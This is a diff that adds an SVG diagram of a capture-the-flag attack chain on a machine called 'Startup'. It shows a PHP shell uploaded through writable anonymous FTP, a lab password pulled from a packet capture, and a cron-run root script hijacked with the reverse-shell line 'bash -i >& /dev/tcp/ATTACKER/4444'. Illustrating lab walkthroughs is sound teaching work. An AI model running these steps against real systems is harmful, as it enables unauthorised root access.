@@ -1,0 +1,63 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 380" width="960" height="380" role="img" aria-label="Startup attack chain: anonymous FTP and writable ftp directory, PHP reverse shell upload, www-data shell, pcap credential leak, lennie access, planner.sh runs print.sh as root">
+  <defs>
+    <marker id="su-arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#6366f1"/>
+    </marker>
+    <style>
+      .t { font-family: -apple-system, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+      .mono { font-family: "SFMono-Regular", Consolas, "Liberation Mono", Menlo, monospace; }
+      .card { fill: #12121a; stroke: #1e1e2e; stroke-width: 1.5; }
+      .title { fill: #e4e4ef; font-size: 20px; font-weight: 600; }
+      .sub { fill: #8888a0; font-size: 13px; }
+      .step { fill: #6366f1; font-size: 12px; font-weight: 700; letter-spacing: 0.08em; }
+      .head { fill: #e4e4ef; font-size: 14px; font-weight: 600; }
+      .body { fill: #a8a8bd; font-size: 12px; }
+      .path { fill: #c7c7dc; font-size: 11.5px; }
+    </style>
+  </defs>
+  <rect x="0.5" y="0.5" width="959" height="379" rx="14" fill="#0f0f16" stroke="#1e1e2e"/>
+  <text class="t title" x="32" y="44">Startup: writable FTP to scheduled root execution</text>
+  <text class="t sub" x="32" y="68">A chain of small misconfigurations, with the credential leak hidden inside a packet capture</text>
+
+  <rect class="card" x="28" y="96" width="205" height="205" rx="10"/>
+  <text class="t step" x="46" y="120">01 · FOOTHOLD</text>
+  <text class="t head" x="46" y="146">Anonymous FTP</text>
+  <text class="t body" x="46" y="172">/ftp is world-writable</text>
+  <text class="t body" x="46" y="191">and served at /files</text>
+  <text class="t mono path" x="46" y="217">put shell.php</text>
+  <text class="t body" x="46" y="243">visit /files/ftp/</text>
+  <text class="t mono path" x="46" y="269">shell.php → www-data</text>
+
+  <rect class="card" x="253" y="96" width="210" height="205" rx="10" stroke="#6366f1"/>
+  <text class="t step" x="271" y="120">02 · LEARN</text>
+  <text class="t head" x="271" y="146">/incidents pcap</text>
+  <text class="t body" x="271" y="172">suspicious.pcapng</text>
+  <text class="t body" x="271" y="191">Follow TCP stream</text>
+  <text class="t mono path" x="271" y="217">sudo -l</text>
+  <text class="t mono path" x="271" y="240">c4ntg3t3n0ughsp1c3</text>
+  <text class="t body" x="271" y="269">password belongs to lennie</text>
+
+  <rect class="card" x="483" y="96" width="205" height="205" rx="10"/>
+  <text class="t step" x="501" y="120">03 · PIVOT</text>
+  <text class="t head" x="501" y="146">Lennie's scripts</text>
+  <text class="t mono path" x="501" y="172">/home/lennie/scripts</text>
+  <text class="t mono path" x="501" y="195">planner.sh</text>
+  <text class="t body" x="501" y="221">runs every minute,</text>
+  <text class="t body" x="501" y="240">executes as root</text>
+  <text class="t body" x="501" y="266">calls /etc/print.sh</text>
+
+  <rect class="card" x="708" y="96" width="225" height="205" rx="10" stroke="#6366f1"/>
+  <text class="t step" x="726" y="120">04 · ROOT</text>
+  <text class="t head" x="726" y="146">Hijack print.sh</text>
+  <text class="t body" x="726" y="172">Append reverse shell</text>
+  <text class="t mono path" x="726" y="198">bash -i &gt;&amp;</text>
+  <text class="t mono path" x="726" y="217">/dev/tcp/ATTACKER/4444</text>
+  <text class="t body" x="726" y="243">wait for cron</text>
+  <text class="t body" x="726" y="269">root shell</text>
+
+  <line x1="235" y1="198" x2="249" y2="198" stroke="#6366f1" stroke-width="2" marker-end="url(#su-arrow)"/>
+  <line x1="465" y1="198" x2="479" y2="198" stroke="#6366f1" stroke-width="2" marker-end="url(#su-arrow)"/>
+  <line x1="690" y1="198" x2="704" y2="198" stroke="#6366f1" stroke-width="2" marker-end="url(#su-arrow)"/>
+
+  <text class="t body" x="32" y="340">The same writable share that grants a web shell also lets the attacker stage the pcap and later the root payload.</text>
+</svg>
